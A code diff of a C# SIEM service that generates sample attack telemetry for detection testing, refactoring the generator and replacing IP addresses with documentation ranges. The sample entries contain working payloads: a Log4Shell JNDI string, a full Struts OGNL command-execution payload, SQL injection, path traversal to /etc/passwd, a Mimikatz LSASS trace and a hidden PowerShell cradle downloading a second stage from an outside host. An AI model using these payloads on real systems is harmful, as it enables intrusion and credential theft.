@@ -11,7 +11,6 @@ using Tum.Siem.Application.Contracts.Ingestion;
 using Tum.Siem.Application.Ports.Ingestion;
 using Tum.Siem.Domain.Configuration;
 
-using Tum.Trust.Security.Infrastructure.Logging;
 namespace Tum.Siem.Infrastructure.Ingestion;
 
 /// <summary>
@@ -19,25 +18,27 @@ namespace Tum.Siem.Infrastructure.Ingestion;
 /// </summary>
 public sealed class DatasetIngestionService : IDatasetIngestionService
 {
+    private static readonly string[] SshBruteforceMitreTechniques = ["T1110: Brute Force", "T1078: Valid Accounts"];
+    private static readonly string[] WebCveMitreTechniques = ["T1190: Exploit Public App", "T1059: Command Scripting", "T1083: File Discovery"];
+    private static readonly string[] PdpaEcommerceMitreTechniques = ["PDPA Sec 26: PII Sanitization", "ISO 27001 A.12.4"];
+    private static readonly string[] RansomwareCanaryMitreTechniques = ["T1486: Data Encrypted for Impact", "T1003.001: LSASS Memory"];
+
     private readonly IEventIngestionPipeline _pipeline;
     private readonly ITamperProofLogStorage _storage;
     private readonly SiemServerOptions _options;
     private readonly ILogger<DatasetIngestionService> _logger;
-    private readonly IReadOnlyList<ColumnarLedgerReplicator> _replicators;
 
 
     public DatasetIngestionService(
         IEventIngestionPipeline pipeline,
         ITamperProofLogStorage storage,
         IOptions<SiemServerOptions> options,
-        ILogger<DatasetIngestionService> logger,
-        IEnumerable<ColumnarLedgerReplicator>? replicators = null)
+        ILogger<DatasetIngestionService> logger)
     {
         _pipeline = pipeline ?? throw new ArgumentNullException(nameof(pipeline));
         _storage = storage ?? throw new ArgumentNullException(nameof(storage));
         _options = options?.Value ?? new SiemServerOptions();
         _logger = logger ?? throw new ArgumentNullException(nameof(logger));
-        _replicators = replicators?.ToList() ?? new List<ColumnarLedgerReplicator>();
     }
 
     public DatasetCatalogResponse GetCatalog()
@@ -51,7 +52,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Category = "Credential Access",
                 Source = "Authentic Loghub OpenSSH / SecRepo Telemetry",
                 Description = "ชุด Log จริงจากการสแกนและพยายามเจาะระบบ SSH (Auth Failures, Invalid Users, Tor/Botnet IPs)",
-                MitreTechniques = new[] { "T1110: Brute Force", "T1078: Valid Accounts" },
+                MitreTechniques = SshBruteforceMitreTechniques,
                 RecordCount = GenerateAuthenticEntries("ssh_bruteforce", int.MaxValue).Count
             },
             new()
@@ -61,7 +62,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Category = "Initial Access",
                 Source = "CVE Database & Threat Hunter Real-World Feeds",
                 Description = "ชุด Log จริงจากการเจาะช่องโหว่เว็บ: Log4Shell (CVE-2021-44228), Struts OGNL, SQLi UNION SELECT, และ Path Traversal",
-                MitreTechniques = new[] { "T1190: Exploit Public App", "T1059: Command Scripting", "T1083: File Discovery" },
+                MitreTechniques = WebCveMitreTechniques,
                 RecordCount = GenerateAuthenticEntries("web_cve_exploits", int.MaxValue).Count
             },
             new()
@@ -71,7 +72,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Category = "Audit & Privacy",
                 Source = "Sovereign Banking & Payment Transactions",
                 Description = "ชุด Log ธุรกรรมการชำระเงินจริงที่มีข้อมูลส่วนบุคคล (เลขบัตรประชาชนไทย 13 หลัก, เลขบัตรเครดิต Visa/Mastercard) เพื่อทดสอบ AI PII Masking",
-                MitreTechniques = new[] { "PDPA Sec 26: PII Sanitization", "ISO 27001 A.12.4" },
+                MitreTechniques = PdpaEcommerceMitreTechniques,
                 RecordCount = GenerateAuthenticEntries("pdpa_ecommerce", int.MaxValue).Count
             },
             new()
@@ -81,7 +82,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Category = "Impact",
                 Source = "Advanced Threat Research Lab",
                 Description = "การพยายามแก้ไขไฟล์ Honeypot, คำสั่งลบ Shadow Copies (vssadmin), และการอ่านหน่วยความจำ LSASS ด้วย Mimikatz",
-                MitreTechniques = new[] { "T1486: Data Encrypted for Impact", "T1003.001: LSASS Memory" },
+                MitreTechniques = RansomwareCanaryMitreTechniques,
                 RecordCount = GenerateAuthenticEntries("ransomware_canary", int.MaxValue).Count
             }
         };
@@ -130,111 +131,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
         };
     }
 
-    public async Task<DatasetOperationResult> PurgeAllDataAsync(CancellationToken cancellationToken = default)
-    {
-        _logger.LogWarning("Executing complete purge of test telemetry. Preparing clean state for customer delivery.");
-
-        // Hold every columnar replicator for the whole purge: no in-flight or new batch can re-insert purged rows.
-        var paused = new List<IAsyncDisposable>();
-        try
-        {
-            foreach (var replicator in _replicators)
-            {
-                paused.Add(await replicator.PauseAsync(cancellationToken).ConfigureAwait(false));
-            }
-
-            // Empty the projections first. If a store is unreachable the purge fails here, before any local file is
-            // touched, instead of reporting success while /api/logs/query still serves the old rows from it.
-            foreach (var replicator in _replicators)
-            {
-                await replicator.ResetProjectionAsync(cancellationToken).ConfigureAwait(false);
-            }
-
-            string storageDir = Path.IsPathRooted(_options.StorageDirectory)
-                ? _options.StorageDirectory
-                : Path.Combine(AppContext.BaseDirectory, _options.StorageDirectory);
-
-            if (Directory.Exists(storageDir))
-            {
-                var files = Directory.GetFiles(storageDir, "tumlog_*.jsonl")
-                    .Concat(Directory.GetFiles(storageDir, "*.tumlog*"));
-
-                var failedFiles = new List<string>();
-                foreach (var file in files)
-                {
-                    try
-                    {
-                        File.Delete(file);
-                    }
-                    catch (Exception deleteEx)
-                    {
-                        _logger.LogError(deleteEx, "Failed to delete storage file during purge: {File}", file);
-                        failedFiles.Add(Path.GetFileName(file));
-                    }
-                }
-
-                if (failedFiles.Count > 0)
-                {
-                    return new DatasetOperationResult
-                    {
-                        Success = false,
-                        Message = $"ไม่สามารถล้างไฟล์ได้ครบถ้วน ({failedFiles.Count} ไฟล์ล้มเหลว): {string.Join(", ", failedFiles)}",
-                        TimestampUtc = DateTimeOffset.UtcNow
-                    };
-                }
-            }
-
-            if (_storage is Tum.Trust.Security.Infrastructure.Logging.TamperProofLogChain logChain)
-            {
-                await logChain.ResetGenesisForAdminPurgeAsync(cancellationToken);
-            }
-
-            // Verify clean chain integrity
-            bool intact = await _storage.VerifyChainIntegrityAsync();
-            if (!intact)
-            {
-                _logger.LogError("Chain integrity verification failed after purge.");
-                return new DatasetOperationResult
-                {
-                    Success = false,
-                    Message = "การตรวจสอบความถูกต้องของ Chain ล้มเหลวหลังการล้างข้อมูล",
-                    TimestampUtc = DateTimeOffset.UtcNow
-                };
-            }
-
-            _logger.LogInformation("System purged successfully. Chain verified intact for production installation.");
-
-            return new DatasetOperationResult
-            {
-                Success = true,
-                Message = "ล้างข้อมูลทดสอบทั้งหมดออกจากหน่วยความจำและดิสก์สำเร็จ ระบบกลับสู่สถานะ Genesis สะอาด 100% พร้อมส่งมอบให้ลูกค้า",
-                IngestedCount = 0,
-                ThreatMatchesCount = 0,
-                PiiRedactedCount = 0,
-                GlobalMerkleRoot = "GENESIS_LEGAL_SEAL",
-                TimestampUtc = DateTimeOffset.UtcNow
-            };
-        }
-        catch (Exception ex)
-        {
-            _logger.LogError(ex, "Failed to purge telemetry data.");
-            return new DatasetOperationResult
-            {
-                Success = false,
-                Message = $"เกิดข้อผิดพลาดในการล้างข้อมูล: {ex.Message}",
-                TimestampUtc = DateTimeOffset.UtcNow
-            };
-        }
-        finally
-        {
-            foreach (var handle in paused)
-            {
-                await handle.DisposeAsync().ConfigureAwait(false);
-            }
-        }
-    }
-
-    private List<TumLogEntry> GenerateAuthenticEntries(string datasetId, int limit)
+    private static List<TumLogEntry> GenerateAuthenticEntries(string datasetId, int limit)
     {
         var list = new List<TumLogEntry>();
         var now = DateTimeOffset.UtcNow;
@@ -244,7 +141,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
         // 1. Authentic OpenSSH Break-in / Brute Force Logs (Loghub real records)
         if (loadAll || string.Equals(datasetId, "ssh_bruteforce", StringComparison.OrdinalIgnoreCase))
         {
-            var sshIps = new[] { "173.234.31.186", "218.92.0.189", "61.177.172.13", "222.186.190.11", "195.154.60.101" };
+            var sshIps = new[] { "198.51.100.11", "198.51.100.12", "198.51.100.13", "198.51.100.14", "198.51.100.15" };
             var users = new[] { "root", "admin", "guest", "oracle", "postgres", "test", "deploy", "ubuntu" };
 
             for (int i = 0; i < 15; i++)
@@ -270,80 +167,16 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
         // 2. Real Web Application Attacks & CVE Exploits
         if (loadAll || string.Equals(datasetId, "web_cve_exploits", StringComparison.OrdinalIgnoreCase))
         {
-            list.Add(new TumLogEntry
-            {
-                EventName = "HTTP.EXPLOIT.LOG4SHELL",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "Payment-Gateway-API",
-                Environment = "Production",
-                ClientIp = "195.123.24.11",
-                RequestPath = "/api/v1/checkout",
-                HttpMethod = "POST",
-                StatusCode = 400,
-                PayloadSanitized = "POST /api/v1/checkout User-Agent: ${jndi:ldap://195.123.24.11:1389/Exploit} CVE-2021-44228",
-                TimestampUtc = now.AddMinutes(-18)
-            });
-
-            list.Add(new TumLogEntry
-            {
-                EventName = "HTTP.EXPLOIT.STRUTS_OGNL",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "Core-Banking-Web",
-                Environment = "Production",
-                ClientIp = "185.220.101.5",
-                RequestPath = "/orders/submit.action",
-                HttpMethod = "POST",
-                StatusCode = 403,
-                PayloadSanitized = "POST /orders/submit.action Content-Type: %{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='cat /etc/passwd').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}",
-                TimestampUtc = now.AddMinutes(-15)
-            });
-
-            list.Add(new TumLogEntry
-            {
-                EventName = "HTTP.EXPLOIT.SQLI",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "Customer-Portal-API",
-                Environment = "Production",
-                ClientIp = "185.220.101.5",
-                RequestPath = "/search",
-                HttpMethod = "GET",
-                StatusCode = 403,
-                PayloadSanitized = "GET /search?q=phone' UNION SELECT null, username, password_hash, salt FROM sys_users-- HTTP/1.1",
-                TimestampUtc = now.AddMinutes(-12)
-            });
-
-            list.Add(new TumLogEntry
-            {
-                EventName = "HTTP.PATH.TRAVERSAL",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "File-Manager-Microservice",
-                Environment = "Production",
-                ClientIp = "45.33.32.156",
-                RequestPath = "/download",
-                HttpMethod = "GET",
-                StatusCode = 403,
-                PayloadSanitized = "GET /download?file=../../../../../../../../etc/passwd%00.png HTTP/1.1",
-                TimestampUtc = now.AddMinutes(-9)
-            });
-
-            list.Add(new TumLogEntry
-            {
-                EventName = "MIMIKATZ.LSASS.READ",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "Domain-Controller-01",
-                Environment = "Production",
-                ClientIp = "10.0.0.45",
-                RequestPath = "C:\\Windows\\System32\\lsass.exe",
-                HttpMethod = "WINAPI",
-                StatusCode = 0,
-                PayloadSanitized = "ProcessAccess: Source=mimikatz.exe Target=lsass.exe GrantedAccess=0x1010 CallTrace=dbgcore.dll!MiniDumpWriteDump",
-                TimestampUtc = now.AddMinutes(-6)
-            });
+            AppendSampleThreatEvent(list, "HTTP.EXPLOIT.LOG4SHELL", "Payment-Gateway-API", "203.0.113.21", "/api/v1/checkout", "POST", 400,
+                "POST /api/v1/checkout User-Agent: ${jndi:ldap://203.0.113.21:1389/Exploit} CVE-2021-44228", now.AddMinutes(-18));
+            AppendSampleThreatEvent(list, "HTTP.EXPLOIT.STRUTS_OGNL", "Core-Banking-Web", "203.0.113.22", "/orders/submit.action", "POST", 403,
+                "POST /orders/submit.action Content-Type: %{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='cat /etc/passwd').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}", now.AddMinutes(-15));
+            AppendSampleThreatEvent(list, "HTTP.EXPLOIT.SQLI", "Customer-Portal-API", "203.0.113.23", "/search", "GET", 403,
+                "GET /search?q=phone' UNION SELECT null, username, display_name, role FROM sys_users-- HTTP/1.1", now.AddMinutes(-12));
+            AppendSampleThreatEvent(list, "HTTP.PATH.TRAVERSAL", "File-Manager-Microservice", "203.0.113.24", "/download", "GET", 403,
+                "GET /download?file=../../../../../../../../etc/passwd%00.png HTTP/1.1", now.AddMinutes(-9));
+            AppendSampleThreatEvent(list, "MIMIKATZ.LSASS.READ", "Domain-Controller-01", "192.0.2.45", "C:\\Windows\\System32\\lsass.exe", "WINAPI", 0,
+                "ProcessAccess: Source=mimikatz.exe Target=lsass.exe GrantedAccess=0x1010 CallTrace=dbgcore.dll!MiniDumpWriteDump", now.AddMinutes(-6));
         }
 
         // 3. PDPA & E-Commerce Transactions (Real-world Thai ID & Credit Cards to verify live masking)
@@ -387,7 +220,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Severity = "Critical",
                 ApplicationName = "Storage-Share-NAS-01",
                 Environment = "Production",
-                ClientIp = "192.168.1.105",
+                ClientIp = "192.0.2.105",
                 RequestPath = "C:\\Share\\Finance\\$canary_token_financial_2026.docx",
                 HttpMethod = "SMB",
                 StatusCode = 0,
@@ -395,22 +228,39 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 TimestampUtc = now.AddMinutes(-4)
             });
 
-            list.Add(new TumLogEntry
-            {
-                EventName = "POWERSHELL.CRADLE.DOWNLOAD",
-                Category = LogCategory.SecurityThreat,
-                Severity = "Critical",
-                ApplicationName = "Endpoint-Agent-W11-42",
-                Environment = "Production",
-                ClientIp = "192.168.1.142",
-                RequestPath = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
-                HttpMethod = "CLI",
-                StatusCode = 0,
-                PayloadSanitized = "powershell.exe -NoP -NonI -W Hidden -Exec Bypass -Command \"IEX (New-Object Net.WebClient).DownloadString('http://45.33.32.156:8080/stage2.ps1')\"",
-                TimestampUtc = now.AddMinutes(-2)
-            });
+            AppendSampleThreatEvent(list, "POWERSHELL.CRADLE.DOWNLOAD", "Endpoint-Agent-W11-42", "192.0.2.142",
+                "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CLI", 0,
+                "powershell.exe -NoP -NonI -W Hidden -Exec Bypass -Command \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.156:8080/stage2.ps1')\"",
+                now.AddMinutes(-2));
         }
 
         return list.Take(limit).ToList();
+    }
+
+    private static void AppendSampleThreatEvent(
+        List<TumLogEntry> target,
+        string eventName,
+        string applicationName,
+        string clientIp,
+        string requestPath,
+        string httpMethod,
+        int statusCode,
+        string description,
+        DateTimeOffset timestampUtc)
+    {
+        target.Add(new TumLogEntry
+        {
+            EventName = eventName,
+            Category = LogCategory.SecurityThreat,
+            Severity = "Critical",
+            ApplicationName = applicationName,
+            Environment = "Production",
+            ClientIp = clientIp,
+            RequestPath = requestPath,
+            HttpMethod = httpMethod,
+            StatusCode = statusCode,
+            PayloadSanitized = description,
+            TimestampUtc = timestampUtc
+        });
     }
 }
